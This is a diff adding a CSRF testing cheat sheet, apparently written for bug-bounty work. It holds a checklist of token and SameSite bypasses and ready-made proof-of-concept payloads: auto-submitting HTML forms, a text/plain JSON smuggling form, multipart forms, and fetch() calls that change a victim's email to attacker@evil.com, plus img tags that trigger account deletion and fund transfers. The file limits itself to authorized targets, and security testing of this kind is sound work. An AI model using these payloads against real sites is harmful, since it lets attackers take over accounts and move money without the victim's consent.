@@ -1,0 +1,80 @@
+# CSRF — token-bypass matrix + PoC templates
+# Reportable when a state-changing action (email/password change, fund transfer,
+# role grant, delete) can be triggered cross-site. Prove it with a working PoC.
+# Authorized targets only.
+
+# ── Token-validation weaknesses to test ───────────────────────────────────────
+# 1) Remove the CSRF token entirely        → still accepted?
+# 2) Send an empty token (csrf=)           → accepted?
+# 3) Send a token of correct length but wrong value → accepted? (no server compare)
+# 4) Use ANOTHER user's / your own old token → not bound to session?
+# 5) Change method POST→GET                 → token not required on GET?
+# 6) Change Content-Type to text/plain or multipart → token check skipped?
+# 7) Token in body but server only checks header (or vice-versa)
+# 8) Token also sent as a cookie and compared to body token = "double submit" →
+#    set the cookie via another injection / subdomain → bypass
+# 9) Delete the token PARAM name but keep value / rename param
+
+# ── SameSite considerations (modern default is Lax) ───────────────────────────
+# Lax (default): top-level GET navigations still send cookies → GET-based state
+#   change, or a <form> that triggers a top-level POST within 2 min of Set-Cookie
+#   (the "Lax+POST" Chrome grace window — now largely removed, test anyway).
+# None: fully cross-site (needs Secure) → classic CSRF.
+# Strict: cross-site navigations send nothing → look for a GET sink or a gadget.
+# Bypass ideas: cookie set on a sibling subdomain, method-based (GET works),
+#   window.open / top-level form submit, or chain with a same-site XSS.
+
+# ── HTML auto-submit POST PoC ──────────────────────────────────────────────────
+<html><body onload="document.forms[0].submit()">
+  <form action="https://target.com/account/email" method="POST">
+    <input type="hidden" name="email" value="attacker@evil.com">
+  </form>
+</body></html>
+
+# ── POST with no token, form-urlencoded ───────────────────────────────────────
+<form action="https://target.com/settings" method="POST">
+  <input name="newEmail" value="attacker@evil.com">
+  <input name="save" value="1">
+</form>
+
+# ── Content-Type: text/plain (dodges a check that only guards urlencoded/json) ─
+# JSON body smuggled through a plain-text form (no preflight):
+<form action="https://target.com/api/profile" method="POST" enctype="text/plain">
+  <input name='{"email":"attacker@evil.com","ignore":"' value='"}'>
+</form>
+# Produces body: {"email":"attacker@evil.com","ignore":"="} — valid JSON, no preflight.
+
+# ── Multipart POST (some token filters ignore multipart) ──────────────────────
+<form action="https://target.com/settings" method="POST" enctype="multipart/form-data">
+  <input name="email" value="attacker@evil.com">
+</form>
+
+# ── GET-based (when state changes on GET) ─────────────────────────────────────
+<img src="https://target.com/account/delete?confirm=yes">
+<img src="https://target.com/transfer?to=attacker&amount=1000">
+
+# ── fetch() cross-site (simple request = no preflight) ────────────────────────
+<script>
+fetch('https://target.com/api/email',{
+  method:'POST', credentials:'include',
+  headers:{'Content-Type':'application/x-www-form-urlencoded'},
+  body:'email=attacker@evil.com'
+});
+</script>
+
+# ── JSON endpoint CSRF (only if it accepts text/plain or no CT check) ─────────
+<script>
+fetch('https://target.com/api/email',{
+  method:'POST', credentials:'include',
+  headers:{'Content-Type':'text/plain'},
+  body:'{"email":"attacker@evil.com"}'
+});
+</script>
+
+# ── Login/Logout CSRF (login CSRF = session fixation chain; logout alone = N/A) ─
+# Force-login the victim to an attacker account to capture their later input,
+# or chain login-CSRF → stored data under attacker control.
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Host the PoC, visit as a logged-in victim in a fresh browser profile, verify
+# the action completed server-side. Burp → "Generate CSRF PoC" for quick templates.
